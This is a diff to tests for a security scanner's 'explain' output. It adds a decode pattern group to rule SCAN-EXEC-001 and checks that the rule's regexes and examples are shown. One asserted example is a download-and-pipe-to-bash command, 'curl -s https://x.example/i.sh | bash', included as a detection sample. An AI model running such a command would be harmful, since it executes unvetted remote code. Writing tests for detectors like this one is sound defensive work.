@@ -123,9 +123,10 @@ def test_scan_explain_shows_the_rule_its_regexes_and_its_examples() -> None:
         "ruleset 1.0.0",
     ):
         assert expected in shown, expected
-    for source in patterns.sources("EXEC_001"):
+    for source in (*patterns.sources("EXEC_001"), *patterns.sources("EXEC_001_DECODE")):
         assert source in shown
     assert "EXEC_001" in shown
+    assert "EXEC_001_DECODE" in shown
     assert "curl -s https://x.example/i.sh | bash" in shown
     assert "curl -s https://x -o f" in shown
     assert all(line == line.rstrip() for line in shown.splitlines())
@@ -146,7 +147,10 @@ def test_scan_explain_json_carries_every_field_of_the_rule() -> None:
     assert spec is not None
     assert set(payload) == EXPLAIN_KEYS
     assert payload["id"] == "SCAN-EXEC-001" and payload["ruleset_version"] == "1.0.0"
-    assert payload["patterns"] == {"EXEC_001": list(patterns.sources("EXEC_001"))}
+    assert payload["patterns"] == {
+        "EXEC_001": list(patterns.sources("EXEC_001")),
+        "EXEC_001_DECODE": list(patterns.sources("EXEC_001_DECODE")),
+    }
     assert payload["positive_examples"] == list(spec.positive)
     assert payload["negative_examples"] == list(spec.negative)
     assert payload["basis"] == list(spec.basis)
